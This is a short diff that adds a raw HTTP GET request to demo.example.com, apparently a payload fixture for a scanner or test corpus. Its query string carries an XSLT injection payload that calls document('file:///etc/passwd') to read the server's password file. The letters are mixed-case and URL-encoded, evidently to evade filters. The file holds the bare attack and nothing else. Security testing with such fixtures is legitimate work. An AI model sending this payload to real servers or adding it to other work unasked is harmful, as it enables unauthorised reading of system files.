@@ -1,0 +1,4 @@
+GET /a?input=<xSl:ApPlY-tEmPlAtEs%20SeLeCt%3D"DoCuMeNt('FiLe:///EtC/pAsSwD')"/> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
